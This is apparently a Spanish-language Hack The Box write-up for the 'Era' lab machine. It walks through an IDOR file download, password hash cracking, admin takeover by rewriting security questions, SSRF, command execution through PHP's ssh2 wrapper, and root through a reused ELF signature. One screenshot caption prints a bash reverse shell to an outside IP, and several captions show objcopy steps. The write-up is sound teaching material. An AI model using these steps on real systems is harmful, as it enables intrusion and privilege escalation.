@@ -1,0 +1,208 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Era - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Era, a medium Hack The Box machine: an IDOR, security-question abuse to take admin, an ssh2 wrapper for RCE, and a reusable ELF signature for root.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Era</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-20">agosto 20, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>24 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">IDOR</span>
+                <span class="writeup-tag">SQLite</span>
+                <span class="writeup-tag">Security Questions</span>
+                <span class="writeup-tag">SSRF</span>
+                <span class="writeup-tag">PHP</span>
+                <span class="writeup-tag">ELF Signature</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/era/era.png" alt="Era" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>Era expone FTP y HTTP:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-08-20 23:17 EDT" width="1139" height="392" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/02.png" alt="http://era.htb/ 200 0K Bootstrap, CountryRESERVEDZZ, Emailsupport@era.htb, HTML5," width="1918" height="387" loading="lazy" decoding="async"></figure>
+<p>La web principal es una agencia de diseño con página de equipo, un buen sitio para recoger usuarios:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/03.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1753" height="895" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/04.png" alt="utive Officer Vice President Senior Manager" width="1327" height="457" loading="lazy" decoding="async"></figure>
+<p>La fuerza bruta de directorios y el fuzzing de vhosts encuentran un segundo sitio, <code>file.era.htb</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/05.png" alt="Output File: /home/lordvortex/Academia/maquinas/maquina/content/reports/http_era.htb/__25-" width="1215" height="454" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/06.png" alt="/usr/1lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled a" width="1899" height="379" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/07.png" alt="http://file.era.htb/ 200 0K CookiesPHPSESSID, CountryRESERVEDZZ, HTML5, HTTPServer" width="1919" height="189" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/08.png" alt="Host file.era.htb:80 was resolved." width="850" height="812" loading="lazy" decoding="async"></figure>
+
+<h2 id="app">El gestor de archivos</h2>
+<p>El sitio fuerza login. Lo interesante es la alternativa: acepta preguntas de seguridad en vez de contraseña:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/09.png" alt="View and manage your uploaded files." width="1912" height="767" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/10.png" alt="ttp://file. era.ht" width="1283" height="843" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/11.png" alt="Alternatively, login using security questions." width="559" height="71" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/12.png" alt="If you&#x27;ve forgotten your password, you can log in by answering your" width="1473" height="968" loading="lazy" decoding="async"></figure>
+<p>Registramos una cuenta y entramos en "Manage Files":</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/13.png" alt="© Update Security" width="1517" height="925" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/14.png" alt="o Update Security" width="1784" height="907" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/15.png" alt="© Update Security" width="1495" height="822" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/16.png" alt="Pretty  Raw  Hex" width="1449" height="479" loading="lazy" decoding="async"></figure>
+<p>Los archivos subidos reciben IDs numéricos, y <code>download.php?id=</code> los sirve. No hay comprobación de propiedad, así que es un IDOR: podemos enumerar todos los archivos del servidor:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/17.png" alt="seq -w 1 9999  dict.txt" width="805" height="106" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/18.png" alt="/usr/1lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled a" width="1913" height="583" loading="lazy" decoding="async"></figure>
+<p>Así vemos archivos de otros usuarios:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/19.png" alt="© Update Security" width="1430" height="801" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/20.png" alt="© Update Security" width="1646" height="929" loading="lazy" decoding="async"></figure>
+<p>FTP también está expuesto, pero el login anónimo está deshabilitado:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/21.png" alt="Name (10.10.11.79:lordvortex): anonymous" width="584" height="306" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/22.png" alt="drwxr-xr-x root root" width="1131" height="796" loading="lazy" decoding="async"></figure>
+
+<h2 id="source">Leyendo el código</h2>
+<p><code>register.php</code> es accesible, así que podemos leer varios PHP y aprender cómo construye consultas la app:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/23.png" alt="5 e download. php" width="808" height="51" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/24.png" alt="1admin_ef01cab31aa$2y$10$wDbohsUaezf74d3sMNRP 1. 093wDxJqphM2mOVVUp41If6WrYr.QPC600Mar" width="1179" height="306" loading="lazy" decoding="async"></figure>
+<p>La base es SQLite y <code>contactDB</code> ejecuta consultas sin sentencias preparadas, por eso varios endpoints parecen inyectables a primera vista:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/25.png" alt="if (isset($_POST&#x27;submitted&#x27;) &amp;&amp; $_POST&#x27;submitted&#x27; == true)" width="1352" height="615" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/26.png" alt="// $column: the column you&#x27;re asking the DB to report back on" width="1075" height="650" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/27.png" alt="/* If the user elected to delete some files, delete those files.&amp; then re-load the list */" width="1312" height="294" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/28.png" alt="$input_auto_delete_enabled = ($_POST&#x27;auto_delete_enabled&#x27; == true);" width="1147" height="631" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/29.png" alt="if ($_POST&#x27;fsubmitted&#x27; == true)" width="1150" height="887" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/30.png" alt="$publish = contactDB(INSERT INTO files (fileid, filepath, fileowner, filedate)" width="1141" height="120" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/31.png" alt="$valid_usernames = contactDB(SELECT user_name FROM users”, 0);" width="814" height="163" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/32.png" alt="require_once(&#x27;functions.global.php&#x27;);" width="1415" height="463" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/33.png" alt="substr($input, 0, 50);" width="420" height="42" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/34.png" alt="if ($_SERVERREQUEST_METHOD === POST)" width="1302" height="530" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/35.png" alt="// Function to contact the database using SQLite3 prepared statements" width="1203" height="612" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/36.png" alt="header(&#x27;location: index.php&#x27;); // user loaded without requesting file by id" width="1393" height="441" loading="lazy" decoding="async"></figure>
+<p>También notamos que <code>files/</code> está protegido por un <code>.htaccess</code> que deniega el acceso. La primera idea es subir nuestro propio <code>.htaccess</code>, pero la app no conserva ese nombre:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/37.png" alt="—= root root 4% b oat bec / 21:19:03 Z0z4 &amp; Lhdex.php" width="1192" height="416" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/38.png" alt="Order allow,deny$" width="371" height="136" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/39.png" alt="Nombre:  ifSG6888" width="1008" height="418" loading="lazy" decoding="async"></figure>
+
+<h2 id="creds">Hashes y claves FTP</h2>
+<p>Crackeamos los hashes de la base con rockyou. Uno es de yuri, y con él entramos a FTP:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/40.png" alt="Loaded 6 password hashes with 6 different salts (bcrypt Blowfish 32/64 X3)" width="1202" height="338" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/41.png" alt="drwxr-xr-x 20 0 4096 Jul 22 08:42 apache2_conf" width="925" height="254" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/42.png" alt="229 Entering Extended Passive Mode (39777)" width="904" height="250" loading="lazy" decoding="async"></figure>
+<p>Dentro no hay mucho que subir, pero sí una clave privada para descargar. Eso importará después:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/43.png" alt=". lordvortex lordvortex 2.7 KB Wed Aug 20 23:54:33 2025  signing.zip" width="1083" height="724" loading="lazy" decoding="async"></figure>
+<p>Seguimos auditando el PHP. El valor de <code>auto_delete</code> parece inyectable, pero no lo es: pasa por una conversión numérica antes de la consulta, así que un payload no numérico acaba siempre en -1:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/44.png" alt="$update_settings = contactDB(UPDATE users SET auto_delete_files_after=$final_auto_delete_" width="1389" height="116" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/45.png" alt="sqlite UPDATE users SET auto_delete_files_after=10 AND (SELECT CASE WHEN (1=1) THEN rando" width="1299" height="124" loading="lazy" decoding="async"></figure>
+<p>Lo mismo con <code>id</code>: se comprueba con <code>is_numeric</code>, que acepta cadenas hex, pero SQL no interpreta una cadena hex arbitraria como sentencia, así que la idea del tamper muere aquí:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/46.png" alt="$input_auto_delete_length = $_POST&#x27;auto_delete_length&#x27;;" width="1611" height="495" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/47.png" alt="$input = htmlspecialchars($input, ENT_QUOTES, &#x27;UTF-8&#x27;);" width="1463" height="317" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/48.png" alt="php  echo stripslashes(hol&#x27;\\\\\\-/a);" width="530" height="113" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/49.png" alt="php  echo htmlspecialchars($hey);" width="469" height="149" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/50.png" alt="preg_replace(&#x27;/a-zA-Z0-9@._-1/, &#x27;&#x27;, $input);" width="660" height="75" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/51.png" alt="php  echo preg_replace(&#x27;/“a-zA-20-9¢._-1/&#x27;, *&#x27;, $hey);" width="712" height="96" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/52.png" alt="header( &#x27; location: index.php&#x27;); // user requested non-numeric (invalid) file id" width="987" height="230" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/53.png" alt="php" width="563" height="320" loading="lazy" decoding="async"></figure>
+<p>Probamos los saneadores para estar seguros de cómo se comportan:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/54.png" alt="header(Content-disposition: attachment; filename=\ .$fileName." width="1054" height="661" loading="lazy" decoding="async"></figure>
+<p>También intentamos una deserialización phar, pero no cuela:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/55.png" alt="1. Create a new PHP file (e.g., create_phar.php ) and add the following code:" width="1179" height="761" loading="lazy" decoding="async"></figure>
+<p>La tabla de usuarios guarda las preguntas y respuestas de seguridad en la base, y esa es la debilidad clave:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/56.png" alt="1admin_ef01cab31aa$2y$10$wDbohsUaezf74d3sMNRP1.093wDxIqphM2mOVVUp41If6WrYr.QPC@Maria0" width="1211" height="149" loading="lazy" decoding="async"></figure>
+
+<h2 id="admin">Tomar admin por las preguntas de seguridad</h2>
+<p>La contraseña de admin no crackea, pero no la necesitamos. La app permite a cualquier usuario logueado actualizar las preguntas de seguridad de cualquier cuenta:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/57.png" alt="If you&#x27;ve forgotten your password, you can log in by answering your" width="748" height="779" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/58.png" alt="New Answer to Security Question 1" width="858" height="704" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/59.png" alt="If the user exists, answers have been updated —" width="767" height="328" loading="lazy" decoding="async"></figure>
+<p>Así que ponemos las preguntas de admin con respuestas que conocemos y entramos por el flujo de preguntas:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/60.png" alt="Automatically delete my files after:" width="1244" height="780" loading="lazy" decoding="async"></figure>
+<p>Somos admin:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/61.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy an" width="909" height="205" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/62.png" alt="8 Import bookmarks... JParrot 05 JHack The Box J OSINT Services  Vuln DB  Privacy and" width="938" height="183" loading="lazy" decoding="async"></figure>
+<p>Como admin podemos usar una función que el usuario normal no tiene: traer una URL remota. Eso nos da un SSRF:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/63.png" alt="Bapacher_conf =files Esiging Bsite Mcredentials Mhashes Bhola.txt Apass ®rce.php user" width="1226" height="209" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/64.png" alt="header( &#x27;Content-Type: application/octet-stream&#x27;);" width="834" height="138" loading="lazy" decoding="async"></figure>
+<p>Probamos aquí el wrapper zip y trucos de phar, pero ninguno funciona. La respuesta vuelve como descarga por el content type, lo que hace doloroso leerla:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/65.png" alt="229 Entering Extended Passive Mode (57037)" width="841" height="788" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/66.png" alt="SRR R R R R R R R e e" width="916" height="248" loading="lazy" decoding="async"></figure>
+
+<h2 id="ssh2">El wrapper ssh2</h2>
+<p>De vuelta en FTP hay extensiones <code>.so</code> compiladas. Una es el wrapper <code>ssh2</code> de PHP, que permite conectar por SSH desde PHP:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/67.png" alt="itps:/wvew.php.net» manual  book ssh2 php £" width="1081" height="775" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/68.png" alt="ssh2.shell:// ssh2.exec:// ssh2.tunnel:// ssh2.sftp:// ssh2.scp:// (PECL)" width="1192" height="538" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/69.png" alt="© ssh2.exec://user:pass@example. com:22/usr/local/bin/somecmd" width="826" height="271" loading="lazy" decoding="async"></figure>
+<p>También encontramos un <code>/etc/passwd</code> legible por la ruta de descarga, que confirma los usuarios locales:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/70.png" alt="81 Import bookmarks... CJParrot 05  Hack The Box J OSINT Services 3Vuln DB  Privacy an" width="1593" height="252" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/71.png" alt="_laurel:x:999:999: : /var/log/laurel:/bin/f" width="451" height="159" loading="lazy" decoding="async"></figure>
+<p>Usando el wrapper ssh2 con credenciales que ya tenemos (las de eric), conseguimos shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/72.png" alt="drwxrwxr-x 3 root root 4096 Jul 22 08:42 ." width="781" height="393" loading="lazy" decoding="async"></figure>
+<p>Desde ahí pasamos a yuri:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/73.png" alt="rwxrwxr-- 3 root devs 4096 Jul 22 08:42 ." width="705" height="363" loading="lazy" decoding="async"></figure>
+
+<h2 id="monitor">El monitor AV y la firma ELF</h2>
+<p>eric pertenece al grupo <code>devs</code>, y el directorio <code>/opt/AV/periodic-checks</code> es escribible por ese grupo. Contiene un <code>status.log</code> y un binario <code>monitor</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/74.png" alt="eric@era:/opt/AV/periodic-checks$ cat status.log" width="656" height="257" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/75.png" alt="system(/bin/bash -c &#x27;bash -i &amp; /dev/tcp/10.10.15.20/9999 0&amp;1&#x27;);" width="865" height="367" loading="lazy" decoding="async"></figure>
+<p>Podemos leer el código del monitor en <code>/tmp/monitor.c</code> y, más importante, reemplazar el binario, salvo que el sistema comprueba su firma:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/76.png" alt="-rwxrwxr-x 1 eric eric 914600 Aug 22 02:23 monitor" width="1383" height="286" loading="lazy" decoding="async"></figure>
+<p>Por eso la clave privada de yuri mencionaba una firma ELF. El flujo es: esperar a que el monitor se regenere, volcar su sección de firma, añadir esa sección a nuestro binario malicioso y reemplazar el monitor:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/77.png" alt="eric@era:/opt/AV/periodic-checks$ objcopy --dump-section" width="1126" height="327" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/78.png" alt="eric@era:/opt/AV/periodic-checks$ objcopy --add-section .text_sig=sig /tmp/monitor" width="933" height="122" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/era/79.png" alt="eric@era:/opt/AV/periodic-checks$ mv /tmp/monitor monitor" width="694" height="83" loading="lazy" decoding="async"></figure>
+<p>Cuando salta la comprobación periódica, nuestro binario corre como root y llama de vuelta:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/era/80.png" alt="bash: cannot set terminal process group (8463): Inappropriate ioctl for device" width="1156" height="416" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Por qué se puede reutilizar la firma</h2>
+<p>La comprobación verifica que el binario lleva una sección <code>.text_sig</code> válida, pero no liga esa firma al hash del archivo. Copiar la sección de un binario firmado legítimamente basta para pasar la comprobación, así que la firma no prueba nada sobre el código que se va a ejecutar.</p>
+
+        </div>
+  </article>
+</body>
+</html>
